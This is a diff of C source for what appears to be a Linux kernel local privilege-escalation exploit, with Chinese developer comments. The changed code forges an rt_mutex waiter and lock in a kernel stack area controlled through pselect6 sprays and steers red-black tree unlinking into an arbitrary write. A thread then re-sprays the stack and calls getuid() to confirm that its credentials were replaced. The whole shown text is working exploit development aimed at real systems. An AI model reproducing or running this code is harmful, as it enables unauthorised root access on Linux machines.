@@ -1680,8 +1680,11 @@ static void stamp_waiter(void)
         long boff = getenv("G12_BUF_OFF") ? strtol(getenv("G12_BUF_OFF"), NULL, 0) : 0x3cd8;
         uint64_t bits = (uint64_t)g_stack_base + (uint64_t)boff;
         uint64_t waiter = bits + 0x08;
-        uint64_t lk = bits + 0x50;   /* ★A289: 假锁整体放进**完全可控**的 0x50..0x78 窗口
-                                      * （0x78 起会被 select 的 res_* 结果写脏 ⇒ owner 变垃圾） */
+        /* ★A323: 假锁放进 **res_ex 全零区** bits+0xc0（每次 pselect 都被 zero_fd_set 清零）
+         * ⇒ wait_lock/rb_root/leftmost/owner 天然全零 ⇒ top_waiter 恒 NULL（不触发 BUG_ON）
+         *   且 [9] owner==0 ⇒ 干净退出 */
+        uint64_t lk = getenv("G12_FX1_LK_OFF") ? bits + (uint64_t)strtoull(getenv("G12_FX1_LK_OFF"), NULL, 0)
+                                               : bits + 0xc0;
         uint64_t target = 0;
         int k;
         if (getenv("G12_FX1_TARGET_REL"))
@@ -1695,7 +1698,8 @@ static void stamp_waiter(void)
         /* ---- waiter->tree（bits+0x08 = waiter+0x00）---- */
         *(uint64_t *)(fs + 0x08) = (target - 8) | (getenv("G12_FX1_BLACK") ? 1ULL : 0ULL);
         /* ★A306: __rb_is_black(pc) = pc&1；RED(0) 跳过 ____rb_erase_color，BLACK(1) 会进再平衡（用来换"先写后崩"的时序）*/
-        *(uint64_t *)(fs + 0x10) = 0;                  /* rb_right  = 0（child==NULL 的干净路径） */
+        *(uint64_t *)(fs + 0x10) = getenv("G12_FX1_CHILD_OFF")   /* ★A325: child（写进 target 的值） */
+            ? (bits + (uint64_t)strtoull(getenv("G12_FX1_CHILD_OFF"), NULL, 0)) : 0;
         *(uint64_t *)(fs + 0x18) = 0;                  /* rb_left   = 0 */
         /* ---- waiter->pi_tree 清空 ---- */
         *(uint64_t *)(fs + 0x20) = 0; *(uint64_t *)(fs + 0x28) = 0; *(uint64_t *)(fs + 0x30) = 0;
@@ -1704,8 +1708,8 @@ static void stamp_waiter(void)
         *(uint64_t *)(fs + 0x40) = lk;                 /* ->lock  */
         *(uint32_t *)(fs + 0x48) = 110;                /* ->prio  （≠ task->prio 才能继续走链） */
         *(uint64_t *)(fs + 0x50) = 0;                  /* ->deadline */
-        /* ---- 假 rt_mutex @ lk = bits+0x50（全部落在可控窗口内）---- */
-        *(uint64_t *)(fs + 0x50) = 0;                  /* wait_lock = 0（同时是 waiter->deadline = 0） */
+        /* ---- 假 rt_mutex：若 lk 在 0xc0 则由 zero_fd_set 保证全零；这里只把 exp 区清 0 ---- */
+        *(uint64_t *)(fs + 0x50) = 0;                  /* waiter->deadline / 也覆盖 exp[0] */
         *(uint64_t *)(fs + 0x58) = 0;
         *(uint64_t *)(fs + 0x60) = 0;                  /* waiters.rb_root.rb_node = 0 */
         /* ★A305: leftmost 指向窗口内的假 waiter X = bits+0x80
@@ -2520,8 +2524,15 @@ static void *w_thr(void *a)
         /* ★A187: raise 与 park 之间不得有 syscall；park 用 pause()（真阻塞、浅帧），
          *        且此后**绝不进入 stamp_waiter()**（它的 syscall 会冲掉喷涂） */
         if (getenv("G12_PARK_SPIN")) {   /* A283: 纯用户态自旋 park —— pause() 的调度器帧会覆盖 waiter+0x00..0x27 */
-            if (getenv("G12_STAMP_FX2")) {   /* ★A293: 触发后由 W 自己 getuid()（cred 已被换成 fake） */
+            if (getenv("G12_FX2_UID")) {   /* ★A324: 触发后由 W 补喷一次（把 pc clobber 掉的 uid 清零）再 getuid() */
                 while (!g_fx2_go) __asm__ __volatile__("yield" ::: "memory");
+                if (getenv("G12_FX2_RESPRAY")) {
+                    long _nf = 320; size_t _sz = 40;
+                    unsigned char *_z = (unsigned char *)calloc(1, _sz * 3);
+                    if (_z) { struct timeval _tv; _tv.tv_sec = 0; _tv.tv_usec = 0;
+                        syscall(SYS_pselect6, (int)_nf, _z, _z + _sz, _z + 2 * _sz, &_tv, (void *)0);
+                        free(_z); }
+                }
                 g_fx2_uid = (int)syscall(SYS_getuid);
                 __sync_synchronize();
             }
@@ -3011,6 +3022,16 @@ static int run_stage(uint64_t pc, uint64_t right)
             ms(2);
         }
         { char _b[64]; snprintf(_b, sizeof _b, "trig-loop n=%d done", _m); mark(_b); }
+        if (getenv("G12_FX2_UID")) {   /* ★A324: 放行 W 做 getuid() 并读回 */
+            int _i2; g_fx2_go = 1; __sync_synchronize();
+            for (_i2 = 0; _i2 < 300 && g_fx2_uid == -12345; _i2++) ms(10);
+            { char _b[96]; snprintf(_b, sizeof _b, "fx2 uid=%d bits=%llx cred=%llx",
+                  (int)g_fx2_uid, (unsigned long long)g_fx2_bits, (unsigned long long)g_fx2_cred); mark(_b); }
+        }
+        { int _f3 = open("/proc/self/comm", O_RDONLY);   /* ★A323: main 自己的 comm（g_task 通常就是 main） */
+          if (_f3 >= 0) { char _c3[64]; int _n3 = (int)read(_f3, _c3, sizeof _c3 - 1);
+              if (_n3 > 0) { _c3[_n3] = 0; { char _b[96]; snprintf(_b, sizeof _b, "comm_self='%s'", _c3); mark(_b); } }
+              close(_f3); } }
         { char _p2[64]; int _f2; snprintf(_p2, sizeof _p2, "/proc/self/task/%d/comm", (int)g_tid_w);
           _f2 = open(_p2, O_RDONLY);
           if (_f2 >= 0) { char _c[64]; int _n = (int)read(_f2, _c, sizeof _c - 1);
